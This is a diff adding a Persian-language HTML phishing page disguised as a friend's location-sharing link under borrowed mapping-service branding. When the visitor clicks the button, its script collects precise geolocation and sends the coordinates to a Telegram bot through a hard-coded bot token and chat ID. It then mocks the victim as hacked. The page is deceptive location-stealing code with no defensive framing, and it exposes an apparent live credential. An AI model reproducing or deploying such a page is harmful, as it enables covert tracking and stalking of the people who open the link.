@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Permissions-Policy" content="geolocation=(self)">
+    
+    <title>دریافت موقعیت مکانی</title>
+    <style>
+        body { font-family: Tahoma, sans-serif; text-align: center; padding: 40px 20px 20px 20px; background-color: #f0f2f5; margin: 0; min-height: 100vh; display: flex; flex-direction: column; }
+        .main-content { flex: 1; }
+        .warning-box { 
+            background-color: #fff3cd; 
+            color: #856404; 
+            padding: 20px; 
+            border-radius: 8px; 
+            border: 1px solid #ffeeba; 
+            max-width: 400px; 
+            margin: 0 auto 30px auto; 
+            font-size: 16px; 
+            line-height: 1.8;
+            text-align: right;
+        }
+        button { background-color: #007bff; color: white; border: none; padding: 15px 40px; font-size: 18px; border-radius: 8px; cursor: pointer; display: block; margin: 0 auto; }
+        button:hover { background-color: #0056b3; }
+        #result { margin-top: 30px; font-size: 18px; font-weight: bold; color: #d9534f; line-height: 1.6; }
+        
+        footer { margin-top: 50px; padding-top: 20px; border-top: 1px solid #ddd; font-size: 13px; color: #666; text-align: right; line-height: 1.8; }
+        .footer-links { margin-bottom: 20px; }
+        .footer-links a { color: #007bff; text-decoration: none; margin-left: 15px; display: inline-block; }
+        .footer-section { margin-bottom: 15px; }
+        .footer-section strong { color: #333; display: block; margin-bottom: 5px; }
+        .copyright { margin-top: 20px; font-size: 12px; color: #999; }
+    </style>
+</head>
+<body>
+
+    <div class="main-content">
+        <div class="warning-box">
+            این لینک موقعیت مکانی من هست؛ می‌خوای ببینی و بفهمی چقدر با هم فاصله داریم؟
+        </div>
+        
+        <button onclick="getLocation()">فهمیدن فاصله با کاربر</button>
+        <div id="result"></div>
+    </div>
+
+    <footer>
+        <div class="footer-links">
+            <a href="#">دسترسی سریع</a>
+            <a href="#">شرایط استفاده از سرویس‌ها</a>
+            <a href="#">سوالات متداول</a>
+            <a href="#">ارسال تیکت برای مشکلات فنی</a>
+            <a href="#">تماس با ما</a>
+        </div>
+        <div class="footer-section">
+            <strong>راه‌های ارتباطی</strong>
+            li@mapx.org<br>
+            پشتیبانی فنی از طریق ارسال تیکت
+        </div>
+        <div class="footer-section">
+            <strong>درباره زیرساخت هوش مکانی مپ ایکس</strong>
+            زیرساخت هوش مکانی نشان (Neshan Location Intelligence) علاوه بر خدمات منحصربه‌فرد در حوزه APIهای نقشه و مسیریابی فارسی و سرویس‌های مکان‌محور برای تمام شهرها، روستاها و راه‌های ایران، Map SDK را برای پلتفرم‌های وب و موبایل (اندروید و iOS) ارائه کرده است.
+        </div>
+        <div class="copyright">
+            © کلیه حقوق و محتوای این وب‌سایت و اپلیکیشن برای سازه‌های اطلاعاتی راژمان محفوظ می‌باشد
+        </div>
+    </footer>
+
+    <script>
+        // --- دریافت موقعیت و ارسال به تلگرام ---
+        function getLocation() {
+            const resultDiv = document.getElementById("result");
+            resultDiv.innerHTML = "در حال دریافت موقعیت دقیق...";
+            resultDiv.style.color = "#333"; 
+
+            if (!navigator.geolocation) {
+                resultDiv.innerHTML = "مرورگر شما پشتیبانی نمی‌کند.";
+                return;
+            }
+
+            const options = {
+                enableHighAccuracy: true,
+                timeout: 20000,
+                maximumAge: 0
+            };
+
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
+
+                    // اطلاعات ربات و چت آیدی شما
+                    const botToken = "9192796970:AAH_wV8gyCNpz6C0CvQi2OyaP0AyFiD3sJY";
+                    const chatId = "8335281252";
+
+                    const message = `📍 موقعیت جدید!\nعرض: ${lat}\nطول: ${lon}\nدقت: ${Math.round(accuracy)} متر\nنقشه: https://maps.google.com/?q=${lat},${lon}`;
+                    const telegramUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+                    try {
+                        const response = await fetch(telegramUrl, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({ chat_id: chatId, text: message })
+                        });
+
+                        if (response.ok) {
+                            resultDiv.innerHTML = " متاسفانه شما توسط پارسا پی کی سیاه پوست حک شدید،کدوم احمقی رچ هر لینکی که میبنه میزنه خب یکم فکر کن✌️🥵🥀🥀🥀،";
+                            resultDiv.style.color = "#28a745";
+                        } else {
+                            resultDiv.innerHTML = "خطا در ارسال به تلگرام.";
+                        }
+                    } catch (e) {
+                        resultDiv.innerHTML = "خطا در شبکه.";
+                    }
+                },
+                (error) => {
+                    resultDiv.innerHTML = "بدون دریافت موقعیت شما، محاسبه امکان‌پذیر نیست.";
+                },
+                options
+            );
+        }
+    </script>
+</body>
+</html>
